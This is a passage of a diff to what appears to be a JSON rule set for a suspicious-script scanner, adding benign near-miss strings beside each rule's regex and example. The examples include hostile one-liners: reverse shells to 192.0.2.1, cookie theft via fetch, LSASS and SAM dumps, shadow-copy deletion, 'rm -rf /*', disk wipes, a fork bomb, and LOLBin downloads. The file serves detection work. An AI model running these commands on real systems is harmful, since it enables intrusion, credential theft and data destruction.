+   "near": "netsh advfirewall show allprofiles"
   },
   {
    "id": "eva_clear_win_logs",
@@ -1354,7 +1412,8 @@
    "re": "\\bwevtutil(?:\\.exe)?\\s+(?:cl|clear-log)\\b|\\b(?:Clear-EventLog|Remove-EventLog)\\b|EventLogSession\\]::GlobalSession\\.ClearLog",
    "flags": "i",
    "why": "Erases evidence of activity.",
-   "ex": "wevtutil cl Security"
+   "ex": "wevtutil cl Security",
+   "near": "wevtutil qe Security /c:5"
   },
   {
    "id": "eva_clear_linux_logs",
@@ -1368,7 +1427,8 @@
    "re": "(?:>\\s*|\\brm\\s+(?:-\\w+\\s+)*|\\bshred\\s+(?:-\\w+\\s+)*|\\btruncate\\s+-s\\s*0\\s+)/var/log/(?:auth|syslog|messages|secure|wtmp|btmp|lastlog)|\\bunset\\s+HISTFILE\\b|\\bhistory\\s+-c\\b|HISTFILE=/dev/null|\\bHISTSIZE=0\\b",
    "flags": "i",
    "why": "Hides the attacker's tracks.",
-   "ex": "history -c"
+   "ex": "history -c",
+   "near": "history | grep ssh"
   },
   {
    "id": "eva_amsi_bypass",
@@ -1382,7 +1442,8 @@
    "re": "amsiInitFailed|AmsiUtils|amsiContext|AmsiScanBuffer|amsi\\.dll",
    "flags": "i",
    "why": "Disables the Antimalware Scan Interface that inspects scripts.",
-   "ex": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')"
+   "ex": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')",
+   "near": "Write-Host 'AMSI scans scripts before they run'"
   },
   {
    "id": "eva_etw_patch",
@@ -1396,7 +1457,8 @@
    "re": "EtwEventWrite|PSEtwLogProvider|etwProvider",
    "flags": "i",
    "why": "Blinds Windows event tracing.",
-   "ex": "EtwEventWrite"
+   "ex": "EtwEventWrite",
+   "near": "Event tracing is a logging facility"
   },
   {
    "id": "eva_logging_off",
@@ -1410,7 +1472,8 @@
    "re": "(?:EnableScriptBlockLogging|ScriptBlockLogging|EnableModuleLogging)[^\\n]{0,60}(?:\\b0\\b|\\$false)",
    "flags": "i",
    "why": "Stops PowerShell from recording what ran.",
-   "ex": "EnableScriptBlockLogging = 0"
+   "ex": "EnableScriptBlockLogging = 0",
+   "near": "EnableScriptBlockLogging = 1"
   },
   {
    "id": "eva_selinux_audit",
@@ -1424,7 +1487,8 @@
    "re": "\\bsetenforce\\s+0\\b|\\bauditctl\\s+-e\\s*0\\b|\\bsystemctl\\s+(?:stop|disable)\\s+(?:auditd|rsyslog|apparmor|firewalld|ufw)\\b",
    "flags": "i",
    "why": "Turns off Linux security controls.",
-   "ex": "setenforce 0"
+   "ex": "setenforce 0",
+   "near": "getenforce"
   },
   {
    "id": "eva_uac_off",
@@ -1438,7 +1502,8 @@
    "re": "EnableLUA[^\\n]{0,40}(?:\\b0\\b|0x0)",
    "flags": "i",
    "why": "Disables User Account Control prompts.",
-   "ex": "EnableLUA /t REG_DWORD /d 0"
+   "ex": "EnableLUA /t REG_DWORD /d 0",
+   "near": "EnableLUA /t REG_DWORD /d 1"
   },
   {
    "id": "eva_timestomp",
@@ -1452,7 +1517,8 @@
    "re": "\\.(?:CreationTime|LastWriteTime|LastAccessTime)\\s*=",
    "flags": "i",
    "why": "Alters timestamps to blend in.",
-   "ex": "$f.LastWriteTime = '2020-01-01'"
+   "ex": "$f.LastWriteTime = '2020-01-01'",
+   "near": "$when = $f.LastWriteTime"
   },
   {
    "id": "eva_vm_check",
@@ -1466,7 +1532,8 @@
    "re": "\\b(?:vboxservice|vmtoolsd|sbiedll|SandboxieDLL|vboxguest)\\b|IsDebuggerPresent",
    "flags": "i",
    "why": "Checks whether it runs in an analysis environment.",
-   "ex": "if (Get-Process vboxservice) { exit }"
+   "ex": "if (Get-Process vboxservice) { exit }",
+   "near": "Get-Process notepad"
   },
   {
    "id": "eva_injection_api",
@@ -1480,7 +1547,8 @@
    "re": "\\b(?:VirtualAlloc(?:Ex)?|WriteProcessMemory|CreateRemoteThread|NtCreateThreadEx|QueueUserAPC|RtlMoveMemory)\\b",
    "flags": "i",
    "why": "Calls used to place code into running processes.",
-   "ex": "[DllImport(\"kernel32\")] static extern IntPtr VirtualAlloc"
+   "ex": "[DllImport(\"kernel32\")] static extern IntPtr VirtualAlloc",
+   "near": "[DllImport(\"user32.dll\")] static extern bool MessageBeep(uint t);"
   },
   {
    "id": "eva_hidden_tmp_file",
@@ -1494,7 +1562,8 @@
    "re": "/(?:tmp|dev/shm|var/tmp)/\\.[\\w-]{2,}",
    "flags": "i",
    "why": "Dot-files in temp directories are a common hiding place.",
-   "ex": "/tmp/.cache1"
+   "ex": "/tmp/.cache1",
+   "near": "/tmp/build_cache"
   },
   {
    "id": "cred_lsass",
@@ -1508,7 +1577,8 @@
    "re": "lsass(?:\\.exe)?\\b[^\\n]{0,80}(?:dump|minidump|procdump|comsvcs)|comsvcs\\.dll[^\\n]{0,40}MiniDump|procdump(?:64)?(?:\\.exe)?\\s+[^\\n]{0,600}lsass|\\bsekurlsa\\b|\\bmimikatz\\b|Invoke-Mimikatz",
    "flags": "i",
    "why": "Reads the Windows memory that holds passwords and hashes.",
-   "ex": "rundll32 comsvcs.dll, MiniDump 624 lsass.dmp full"
+   "ex": "rundll32 comsvcs.dll, MiniDump 624 lsass.dmp full",
+   "near": "tasklist | findstr svchost"
   },
   {
    "id": "cred_sam_ntds",
@@ -1522,7 +1592,8 @@
    "re": "\\breg(?:\\.exe)?\\s+save\\s+hk(?:lm|ey_local_machine)\\\\(?:sam|system|security)\\b|\\bntds\\.dit\\b|\\bntdsutil\\b",
    "flags": "i",
    "why": "Copies the offline password databases.",
-   "ex": "reg save HKLM\\SAM sam.save"
+   "ex": "reg save HKLM\\SAM sam.save",
+   "near": "reg query HKLM\\Software\\Vendor"
   },
   {
    "id": "cred_etc_shadow",
@@ -1536,7 +1607,8 @@
    "re": "/etc/shadow\\b",
    "flags": "i",
    "why": "Linux password hashes.",
-   "ex": "cat /etc/shadow"
+   "ex": "cat /etc/shadow",
+   "near": "man shadow"
   },
   {
    "id": "cred_browser_store",
@@ -1550,7 +1622,8 @@
    "re": "Google\\\\Chrome\\\\User Data|Microsoft\\\\Edge\\\\User Data|Mozilla\\\\Firefox\\\\Profiles|BraveSoftware|\\.config/(?:google-chrome|chromium|BraveSoftware)|Application Support/(?:Google/Chrome|Firefox)|\\blogins\\.json\\b|\\bkey4\\.db\\b|Login Data",
    "flags": "i",
    "why": "Targets saved passwords and cookies.",
-   "ex": "copy \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Login Data\" x"
+   "ex": "copy \"%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Login Data\" x",
+   "near": "copy README.txt backup.txt"
   },
   {
    "id": "cred_ssh_keys",
@@ -1564,7 +1637,8 @@
    "re": "[\\\\/]\\.ssh[\\\\/]id_[a-z0-9_]+(?!\\.pub)\\b|\\bid_(?:rsa|ed25519|ecdsa)\\b(?!\\.pub)",
    "flags": "i",
    "why": "Reads private keys that unlock other servers.",
-   "ex": "cat ~/.ssh/id_rsa"
+   "ex": "cat ~/.ssh/id_rsa",
+   "near": "cat ~/.ssh/config"
   },
   {
    "id": "cred_secret_files",
@@ -1578,7 +1652,8 @@
    "re": "\\.aws[\\\\/]credentials|\\.git-credentials|\\.docker[\\\\/]config\\.json|\\.kube[\\\\/]config",
    "flags": "i",
    "why": "Cloud keys and tokens are stored here.",
-   "ex": "cat ~/.aws/credentials"
+   "ex": "cat ~/.aws/credentials",
+   "near": "cat ~/.gitconfig"
   },
   {
    "id": "cred_keylogger",
@@ -1592,7 +1667,8 @@
    "re": "\\b(?:GetAsyncKeyState|SetWindowsHookEx[AW]?|GetKeyboardState|pynput\\.keyboard)\\b|\\bkeylogger\\b",
    "flags": "i",
    "why": "Records what the user types.",
-   "ex": "GetAsyncKeyState"
+   "ex": "GetAsyncKeyState",
+   "near": "show the keyboard shortcuts help"
   },
   {
    "id": "cred_wallets",
@@ -1606,7 +1682,8 @@
    "re": "\\bwallet\\.dat\\b|exodus\\.wallet|\\\\Electrum\\\\wallets|nkbihfbeogaeaoehlefnkodbefgpgknn|seed phrase|\\.keystore\\b",
    "flags": "i",
    "why": "Theft of wallet data and seed phrases.",
-   "ex": "copy wallet.dat x"
+   "ex": "copy wallet.dat x",
+   "near": "copy readme.txt x"
   },
   {
    "id": "cred_prompt",
@@ -1620,7 +1697,8 @@
    "re": "\\bCredUIPromptForCredentials\\b|\\bGet-Credential\\b[^\\n]{0,100}(?:message|please|update|session)",
    "flags": "i",
    "why": "Pops up a fake password dialog.",
-   "ex": "Get-Credential -Message \"Please sign in again\""
+   "ex": "Get-Credential -Message \"Please sign in again\"",
+   "near": "$name = $env:COMPUTERNAME"
   },
   {
    "id": "cred_cmdkey",
@@ -1634,7 +1712,8 @@
    "re": "\\bcmdkey\\s+/list\\b|\\bvaultcmd\\b",
    "flags": "i",
    "why": "Reads saved Windows credentials.",
-   "ex": "cmdkey /list"
+   "ex": "cmdkey /list",
+   "near": "echo the key is stored elsewhere"
   },
   {
    "id": "cred_cookie_exfil",
@@ -1648,7 +1727,8 @@
    "re": "document\\.cookie(?!\\s*=|\\.(?:indexOf|match|split|replace|length|test|search))[\\s\\S]{0,200}(?:fetch\\s*\\(|XMLHttpRequest|sendBeacon)|(?:fetch\\s*\\(|XMLHttpRequest|sendBeacon|\\.src\\s*=|location(?:\\.href)?\\s*=)[^\\n]{0,200}document\\.cookie(?!\\s*=|\\.(?:indexOf|match|split|replace|length|test|search))",
    "flags": "i",
    "why": "Steals session cookies.",
-   "ex": "fetch('http://example.invalid/?c='+document.cookie)"
+   "ex": "fetch('http://example.invalid/?c='+document.cookie)",
+   "near": "document.cookie = 'theme=dark'"
   },
   {
    "id": "exf_webhook",
@@ -1662,7 +1742,8 @@
    "re": "discord(?:app)?\\.com/api/webhooks/\\d+|api\\.telegram\\.org/bot\\d+:|hooks\\.slack\\.com/services/T|webhook\\.site/|\\btransfer\\.sh\\b|\\bngrok\\.(?:io|app|dev)\\b|requestbin|\\binteract\\.sh\\b|pipedream\\.net|pastebin\\.com/api",
    "flags": "i",
    "why": "Chat webhooks and tunnel services are favourite places to send stolen data.",
-   "ex": "https://discord.com/api/webhooks/123456789/token-example"
+   "ex": "https://discord.com/api/webhooks/123456789/token-example",
+   "near": "https://discord.com/developers/docs/intro"
   },
   {
    "id": "exf_screen_clip",
@@ -1676,7 +1757,8 @@
    "re": "\\bCopyFromScreen\\b|\\bImageGrab\\.grab\\b|\\bGetClipboardData\\b|\\bGet-Clipboard\\b|\\bpyperclip\\.paste\\b",
    "flags": "i",
    "why": "Captures screen or clipboard contents.",
-   "ex": "ImageGrab.grab()"
+   "ex": "ImageGrab.grab()",
+   "near": "ImageGrab is part of the Pillow library"
   },
   {
    "id": "rans_shadow_delete",
@@ -1690,7 +1772,8 @@
    "re": "\\bvssadmin(?:\\.exe)?\\s+delete\\s+shadows|\\bwmic\\s+shadowcopy\\s+delete|Win32_ShadowCopy[^\\n]{0,600}Delete|\\bdiskshadow\\b[^\\n]{0,600}delete\\s+shadows|\\bresize\\s+shadowstorage",
    "flags": "i",
    "why": "Removes Windows backups so files cannot be restored. A core ransomware step.",
-   "ex": "vssadmin delete shadows /all /quiet"
+   "ex": "vssadmin delete shadows /all /quiet",
+   "near": "vssadmin list shadows"
   },
   {
    "id": "rans_recovery_off",
@@ -1704,7 +1787,8 @@
    "re": "\\bbcdedit(?:\\.exe)?\\s+[^\\n]{0,600}(?:recoveryenabled\\s+no|bootstatuspolicy\\s+ignoreallfailures)|\\bwbadmin(?:\\.exe)?\\s+delete\\s+(?:catalog|systemstatebackup|backup)",
    "flags": "i",
    "why": "Disables boot recovery or deletes backups.",
-   "ex": "bcdedit /set {default} recoveryenabled no"
+   "ex": "bcdedit /set {default} recoveryenabled no",
+   "near": "bcdedit /enum"
   },
   {
    "id": "rans_stop_services",
@@ -1718,7 +1802,8 @@
    "re": "\\b(?:net\\s+stop|taskkill\\s+/f\\s+/im|Stop-Service|sc\\s+stop)\\s+[^\\n]{0,600}(?:sql|veeam|backup|vss|sophos|mysql|oracle|exchange)",
    "flags": "i",
    "why": "Stops services so their files can be encrypted or destroyed.",
-   "ex": "net stop MSSQLSERVER"
+   "ex": "net stop MSSQLSERVER",
+   "near": "net start MSSQLSERVER"
   },
   {
    "id": "rans_encrypt_loop",
@@ -1732,7 +1817,8 @@
    "re": "(?:\\bAES\\b|Rijndael|\\bFernet\\b|CreateEncryptor|openssl\\s+enc|gpg\\s+(?:-c|--symmetric))[\\s\\S]{0,300}?(?:Get-ChildItem|os\\.walk|glob\\.glob|\\bfind\\s+/|\\bfor\\s+\\w+\\s+in\\b|GetFiles|-Recurse)|(?:Get-ChildItem|os\\.walk|glob\\.glob|\\bfind\\s+/|GetFiles|-Recurse)[\\s\\S]{0,300}?(?:\\bAES\\b|Rijndael|\\bFernet\\b|CreateEncryptor|openssl\\s+enc|gpg\\s+(?:-c|--symmetric))",
    "flags": "i",
    "why": "File walking combined with encryption is how ransomware works.",
-   "ex": "for f in os.walk('/data'): Fernet(k).encrypt(x)"
+   "ex": "for f in os.walk('/data'): Fernet(k).encrypt(x)",
+   "near": "for f in os.listdir('.'): print(f)"
   },
   {
    "id": "rans_rename_ext",
@@ -1746,7 +1832,8 @@
    "re": "(?:Rename-Item|Move-Item|os\\.rename|\\bmv\\b|\\bren\\b)[^\\n]{0,100}\\.(?:locked|lockbit|encrypted|crypted|wncry|akira|royal|blackcat)\\b",
    "flags": "i",
    "why": "Appends a ransom extension to files.",
-   "ex": "Rename-Item $f ($f.Name + '.locked')"
+   "ex": "Rename-Item $f ($f.Name + '.locked')",
+   "near": "Rename-Item old.txt new.txt"
   },
   {
    "id": "rans_note",
@@ -1760,7 +1847,8 @@
    "re": "YOUR FILES (?:HAVE BEEN|ARE) ENCRYPTED|Restore[-_ ]My[-_ ]Files|README[-_ ]?TO[-_ ]?DECRYPT|HOW[_ ]TO[_ ]DECRYPT|decrypt(?:ion)?\\s+(?:key|instructions)[^\\n]{0,60}(?:bitcoin|BTC|monero|XMR|tor browser|\\.onion)",
    "flags": "i",
    "why": "Text typical of a ransom note.",
-   "ex": "YOUR FILES ARE ENCRYPTED. Contact us."
+   "ex": "YOUR FILES ARE ENCRYPTED. Contact us.",
+   "near": "Your files are backed up nightly. Contact the helpdesk if needed."
   },
   {
    "id": "des_rm_root",
@@ -1774,7 +1862,8 @@
    "re": "\\brm\\s+-[a-z]*r[a-z]*f?[a-z]*\\s+(?:--no-preserve-root\\s+)?(?:/(?:\\s|\\*|$)|/\\*|~/?(?:\\s|$)|\\$HOME\\b)|\\bdel\\s+/[a-z]*[fsq][a-z]*\\s+/[a-z]*[sq][^\\n]{0,600}\\b[a-z]:\\\\|\\bRemove-Item\\s+[^\\n]{0,600}-Recurse[^\\n]{0,600}-Force[^\\n]{0,600}(?:C:\\\\|\\$env:USERPROFILE|\\$HOME)",
    "flags": "i",
    "why": "Deletes everything it can reach.",
-   "ex": "rm -rf /*"
+   "ex": "rm -rf /*",
+   "near": "rm -rf ./build"
   },
   {
    "id": "des_wipe_disk",
@@ -1788,7 +1877,8 @@
    "re": "\\bdd\\s+if=/dev/(?:zero|urandom)\\s+of=/dev/(?:sd|nvme|hd|mmcblk)|\\bmkfs(?:\\.\\w+)?\\s+/dev/|\\bformat\\s+[a-z]:\\s*/|\\bcipher\\s+/w:|\\bshred\\s+(?:-\\w+\\s+)*/dev/",
    "flags": "i",
    "why": "Overwrites or formats a disk.",
-   "ex": "dd if=/dev/zero of=/dev/sda"
+   "ex": "dd if=/dev/zero of=/dev/sda",
+   "near": "dd if=disk.img of=copy.img bs=1M"
   },
   {
    "id": "des_fork_bomb",
@@ -1802,7 +1892,8 @@
    "re": ":\\(\\)\\s*\\{\\s*:\\s*\\|\\s*:\\s*&\\s*\\}\\s*;\\s*:",
    "flags": "i",
    "why": "Exhausts the machine until it freezes.",
-   "ex": ":(){ :|:& };:"
+   "ex": ":(){ :|:& };:",
+   "near": "function greet() { echo hi; }"
   },
   {
    "id": "des_crypto_miner",
@@ -1816,7 +1907,8 @@
    "re": "stratum\\+(?:tcp|ssl)://|\\bxmrig\\b|\\bminerd\\b|\\bcpuminer\\b|--donate-level|pool\\.minexmr|nanopool\\.org",
    "flags": "i",
    "why": "Uses the machine's power to mine coins.",
-   "ex": "stratum+tcp://pool.example.invalid:3333"
+   "ex": "stratum+tcp://pool.example.invalid:3333",
+   "near": "mining pools use a text protocol over tcp"
   },
   {
    "id": "rev_bash_dev_tcp",
@@ -1830,7 +1922,8 @@
    "re": "/dev/(?:tcp|udp)/[\\w.$-]+/\\d+",
    "flags": "i",
    "why": "Opens a network connection from the shell, giving a remote attacker control.",
-   "ex": "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1"
+   "ex": "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1",
+   "near": "bash -c 'echo hi'"
   },
   {
    "id": "rev_netcat_exec",
@@ -1844,7 +1937,8 @@
    "re": "\\b(?:nc|ncat|netcat)(?:\\.exe)?\\b[^\\n]{0,600}\\s-(?:e|c)\\s+\\S*(?:sh|cmd|powershell)|\\bmkfifo\\s+\\S+[^\\n]{0,600}\\b(?:nc|ncat)\\b",
    "flags": "i",
    "why": "Attaches a shell to a network socket.",
-   "ex": "nc -e /bin/sh 192.0.2.1 4444"
+   "ex": "nc -e /bin/sh 192.0.2.1 4444",
+   "near": "nc -zv host 22"
   },
   {
    "id": "rev_python",
@@ -1858,7 +1952,8 @@
    "re": "socket\\.socket\\([^\\n]{0,600}\\)[\\s\\S]{0,250}?(?:os\\.dup2\\(|pty\\.spawn|subprocess\\.call\\(\\s*\\[?[\\\"']/bin/(?:ba)?sh)",
    "flags": "i",
    "why": "Connects out and hands over a shell.",
-   "ex": "s=socket.socket(); os.dup2(s.fileno(),0); pty.spawn('/bin/sh')"
+   "ex": "s=socket.socket(); os.dup2(s.fileno(),0); pty.spawn('/bin/sh')",
+   "near": "import socket; s = socket.socket(); s.connect(('127.0.0.1', 80)); s.close()"
   },
   {
    "id": "rev_powershell",
@@ -1872,7 +1967,8 @@
    "re": "(?:System\\.Net\\.Sockets\\.TCPClient|Net\\.Sockets\\.TCPClient)[\\s\\S]{0,500}?(?:GetStream|\\$stream|\\biex\\b|Invoke-Expression)",
    "flags": "i",
    "why": "Opens a socket and runs commands from it.",
-   "ex": "New-Object System.Net.Sockets.TCPClient('192.0.2.1',4444); $s=$c.GetStream()"
+   "ex": "New-Object System.Net.Sockets.TCPClient('192.0.2.1',4444); $s=$c.GetStream()",
+   "near": "Test-NetConnection example.invalid -Port 443"
   },
   {
    "id": "rev_socat",
@@ -1883,10 +1979,11 @@
    "lang": [
     "any"
    ],
-   "re": "\\bsocat\\s+[^\\n]{0,600}exec:[^\\n]{0,600}(?:tcp|openssl)|\\bsocat\\s+[^\\n]{0,600}(?:tcp|openssl)[^\\n]{0,600}exec:",
+   "re": "\\bsocat\\s(?=[^\\n]{0,400}exec:)[^\\n]{0,400}(?:tcp|openssl)",
    "flags": "i",
    "why": "Binds a shell to a connection.",
-   "ex": "socat exec:'bash -li',pty tcp:192.0.2.1:4444"
+   "ex": "socat exec:'bash -li',pty tcp:192.0.2.1:4444",
+   "near": "socat -V"
   },
   {
    "id": "rev_php_fsockopen",
@@ -1897,10 +1994,11 @@
    "lang": [
     "any"
    ],
-   "re": "\\bfsockopen\\s*\\([^\\n]{0,600}[\\s\\S]{0,250}?(?:proc_open|shell_exec|\\bexec\\b|passthru|\\bsystem\\b)",
+   "re": "\\bfsockopen\\s*\\([^\\n]{0,200}\\)[\\s\\S]{0,300}?(?:proc_open|shell_exec|\\bexec\\b|passthru|\\bsystem\\b)",
    "flags": "i",
    "why": "Opens a socket and runs commands.",
-   "ex": "$s=fsockopen('192.0.2.1',4444); proc_open('/bin/sh',$d,$p);"
+   "ex": "$s=fsockopen('192.0.2.1',4444); proc_open('/bin/sh',$d,$p);",
+   "near": "echo 'hello';"
   },
   {
    "id": "rev_ruby_perl",
@@ -1914,7 +2012,8 @@
    "re": "\\b(?:ruby|perl)\\s+-\\w*e\\s+[\\\"'][^\\n]{0,600}(?:TCPSocket|Socket)[^\\n]{0,600}(?:exec|sh)",
    "flags": "i",
    "why": "One-liner reverse shell.",
-   "ex": "perl -e 'use Socket; exec(\"/bin/sh\")'"
+   "ex": "perl -e 'use Socket; exec(\"/bin/sh\")'",
+   "near": "perl -e 'print 1'"
   },
   {
    "id": "rev_framework_names",
@@ -1928,7 +2027,8 @@
    "re": "\\bmsfvenom\\b|\\bmeterpreter\\b|windows/(?:x64/)?meterpreter|\\breverse_tcp\\b|\\\\\\\\\\.\\\\pipe\\\\(?:msagent_|MSSE-|postex_)|%COMSPEC%\\s*/b\\s*/c\\s*start\\s*/b\\s*/min\\s*powershell",
    "flags": "i",
    "why": "Names of well-known attack frameworks and their default artefacts.",
-   "ex": "windows/meterpreter/reverse_tcp"
+   "ex": "windows/meterpreter/reverse_tcp",
+   "near": "see the reverse proxy docs"
   },
   {
    "id": "c2_onion",
@@ -1942,7 +2042,8 @@
    "re": "\\b[a-z2-7]{16,56}\\.onion\\b",
    "flags": "i",
    "why": "Tor addresses appear in ransomware notes and some command-and-control setups.",
-   "ex": "abcdefghijklmnop.onion"
+   "ex": "abcdefghijklmnop.onion",
+   "near": "onion soup recipe"
   },
   {
    "id": "lol_certutil",
@@ -1956,7 +2057,8 @@
    "re": "\\bcertutil(?:\\.exe)?\\b[^\\n]{0,600}-(?:urlcache|verifyctl|decode|encode)\\b",
    "flags": "i",
    "why": "certutil is a signed Windows tool abused to download and decode files.",
-   "ex": "certutil -urlcache -split -f http://example.invalid/a a.exe"
+   "ex": "certutil -urlcache -split -f http://example.invalid/a a.exe",
+   "near": "certutil -hashfile a.bin SHA256"
   },
   {
    "id": "lol_bitsadmin",
@@ -1970,7 +2072,8 @@
    "re": "\\bbitsadmin(?:\\.exe)?\\b[^\\n]{0,600}/(?:transfer|create|addfile|setnotifycmdline)",
    "flags": "i",
    "why": "BITS jobs download or run content in the background.",
-   "ex": "bitsadmin /transfer j http://example.invalid/a a.exe"
+   "ex": "bitsadmin /transfer j http://example.invalid/a a.exe",
+   "near": "bitsadmin /list"
   },
   {
    "id": "lol_mshta",
@@ -1984,7 +2087,8 @@
    "re": "\\bmshta(?:\\.exe)?\\b[^\\n]{0,600}(?:https?:|vbscript:|javascript:|\\.hta\\b)",
    "flags": "i",
    "why": "mshta runs HTML applications and inline scripts outside the browser sandbox.",
-   "ex": "mshta http://example.invalid/a.hta"
+   "ex": "mshta http://example.invalid/a.hta",
+   "near": "echo open the help page"
   },
   {
    "id": "lol_regsvr32",
@@ -1998,7 +2102,8 @@
    "re": "\\bregsvr32(?:\\.exe)?\\b[^\\n]{0,600}(?:/i:|scrobj\\.dll|https?:)",
    "flags": "i",
    "why": "Squiblydoo technique: loads a scriptlet without an installer.",
-   "ex": "regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll"
+   "ex": "regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll",
+   "near": "regsvr32 /s mylib.dll"
   },
   {
    "id": "lol_rundll32_abuse",
@@ -2012,7 +2117,8 @@
    "re": "\\brundll32(?:\\.exe)?\\b[^\\n]{0,600}(?:javascript:|vbscript:|comsvcs\\.dll|advpack\\.dll|ieadvpack|url\\.dll,\\s*(?:OpenURL|FileProtocolHandler)|pcwutl\\.dll|zipfldr\\.dll|\\\\\\\\[\\w.]+\\\\)",
    "flags": "i",
    "why": "rundll32 can run script or remote DLLs.",
-   "ex": "rundll32 javascript:\"\\..\\mshtml,RunHTMLApplication\""
+   "ex": "rundll32 javascript:\"\\..\\mshtml,RunHTMLApplication\"",
+   "near": "rundll32 printui.dll,PrintUIEntry /?"
   },
   {
    "id": "lol_wmic",
@@ -2026,7 +2132,8 @@
    "re": "\\bwmic(?:\\.exe)?\\b[^\\n]{0,600}(?:process\\s+call\\s+create|/node:|/format:[\\\"']?https?:)",
    "flags": "i",
    "why": "WMI command line used to start processes, often remotely.",
-   "ex": "wmic process call create \"cmd.exe /c calc\""
+   "ex": "wmic process call create \"cmd.exe /c calc\"",
+   "near": "wmic os get caption"
   },
   {
    "id": "lol_wscript",
@@ -2040,7 +2147,8 @@
    "re": "\\b(?:wscript|cscript)(?:\\.exe)?\\b[^\\n]{0,600}(?:\\.(?:vbs|vbe|js|jse|wsf)\\b|//e:)",
    "flags": "i",
    "why": "Runs a script through Windows Script Host.",
-   "ex": "wscript //B x.vbs"
+   "ex": "wscript //B x.vbs",
+   "near": "WScript.Echo 'hello'"
   },
   {
    "id": "lol_msiexec_remote",
@@ -2054,7 +2162,8 @@
    "re": "\\bmsiexec(?:\\.exe)?\\b[^\\n]{0,600}/[iq][^\\n]{0,600}https?://",
    "flags": "i",
    "why": "Installs a remote package silently.",
-   "ex": "msiexec /q /i http://example.invalid/a.msi"
+   "ex": "msiexec /q /i http://example.invalid/a.msi",
+   "near": "msiexec /i C:\\setup\\app.msi /qn"
   },
   {
    "id": "lol_misc",
@@ -2068,7 +2177,8 @@
    "re": "\\bcmstp(?:\\.exe)?\\b[^\\n]{0,600}/s|\\bforfiles(?:\\.exe)?\\b[^\\n]{0,600}/c|\\bpcalua(?:\\.exe)?\\b[^\\n]{0,600}-a|\\b(?:installutil|regasm|regsvcs)(?:\\.exe)?\\b[^\\n]{0,600}(?:/U|\\\\Temp\\\\)|\\bmsbuild(?:\\.exe)?\\b[^\\n]{0,600}(?:\\.xml|\\.csproj|\\.proj|\\\\Temp\\\\)",
    "flags": "i",
    "why": "Signed Microsoft binaries that can launch other code.",
-   "ex": "forfiles /p c:\\windows /m notepad.exe /c calc"
+   "ex": "forfiles /p c:\\windows /m notepad.exe /c calc",
+   "near": "echo done"
   },
   {
    "id": "lol_cmd_chain",
@@ -2082,7 +2192,8 @@
    "re": "\\bcmd(?:\\.exe)?\\s+/[ck]\\s+[^\\n]{0,600}(?:powershell|mshta|certutil|bitsadmin|wscript|cscript)",
    "flags": "i",
    "why": "cmd used as a launcher for another tool.",
-   "ex": "cmd /c powershell Get-Date"
+   "ex": "cmd /c powershell Get-Date",
+   "near": "cmd /c dir"
   },
   {
    "id": "lol_psexec_admin",
@@ -2096,7 +2207,8 @@
    "re": "\\bpsexec(?:64)?(?:\\.exe)?\\b[^\\n]{0,600}\\\\\\\\|\\bnet\\s+use\\s+\\\\\\\\[^\\s\\\\]+\\\\(?:c|admin|ipc)\\$",
    "flags": "i",
    "why": "Moves to other machines using administrative shares.",
-   "ex": "psexec \\\\host cmd"
+   "ex": "psexec \\\\host cmd",
+   "near": "echo run the tool"
   },
   {
    "id": "lol_reg_add",
@@ -2110,7 +2222,8 @@
    "re": "\\breg(?:\\.exe)?\\s+add\\b",
    "flags": "i",
    "why": "Registry edits from a script. Weak on its own.",
-   "ex": "reg add HKCU\\Software\\X /v a /d b"
+   "ex": "reg add HKCU\\Software\\X /v a /d b",
+   "near": "reg query HKCU\\Software\\X"
   },
   {
    "id": "disc_scan",
@@ -2124,7 +2237,155 @@
    "re": "\\b(?:nmap|masscan|zmap)\\b\\s+-",
    "flags": "i",
    "why": "Port scanning tools.",
-   "ex": "nmap -sV 192.0.2.0/24"
+   "ex": "nmap -sV 192.0.2.0/24",
+   "near": "ping -c 1 192.0.2.1"
+  },
+  {
+   "id": "hta_application",
+   "title": "HTML Application (HTA) file",
+   "cat": "document",
+   "sev": "medium",
+   "attack": "T1218.005",
+   "lang": [
+    "any"
+   ],
+   "re": "<hta:application\\b",
+   "why": "An HTA is a web page that Windows runs as a program with the user's full rights (through mshta.exe). It is a common phishing payload. Legitimate HTAs exist in old admin tools.",
+   "ex": "<hta:application id=\"x\" applicationname=\"Update\" />",
+   "near": "<html><body>hello</body></html>"
+  },
+  {
+   "id": "html_smuggling",
+   "title": "HTML smuggling: a large embedded blob is turned into a downloaded file",
+   "cat": "download",
+   "sev": "high",
+   "attack": "T1027.006",
+   "lang": [
+    "any"
+   ],
+   "re": "[\\\"'][A-Za-z0-9+/=]{200,}[\\\"'][\\s\\S]{0,1500}(?:createObjectURL|msSaveOrOpenBlob)|(?:createObjectURL|msSaveOrOpenBlob)[\\s\\S]{0,1500}[\\\"'][A-Za-z0-9+/=]{200,}[\\\"']",
+   "flags": "i",
+   "why": "The page carries a file as encoded text inside itself and builds the download in the browser, so no file is fetched that a proxy could inspect. Phishing pages use this to deliver ISO, ZIP and EXE payloads.",
+   "ex": "var d=\"QUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJDQUJD\";var b=new Blob([atob(d)]);a.href=URL.createObjectURL(b);a.download='i.iso';",
+   "near": "var csv=rows.join('\\n');var b=new Blob([csv]);a.href=URL.createObjectURL(b);a.download='export.csv';a.click();"
+  }
+ ],
+ "benign_context": [
+  {
+   "id": "installer_nsis",
+   "label": "Looks like an NSIS installer",
+   "applies": "file",
+   "re": "Nullsoft Install System|NSIS Error",
+   "note": "Installers legitimately write files, edit the registry, create shortcuts and services. Findings about persistence or downloads may be normal installer behaviour. Check who published it.",
+   "affects": [
+    "persistence",
+    "evasion",
+    "download"
+   ]
+  },
+  {
+   "id": "installer_inno",
+   "label": "Looks like an Inno Setup installer",
+   "applies": "file",
+   "re": "Inno Setup Setup Data|This installation was built with Inno Setup",
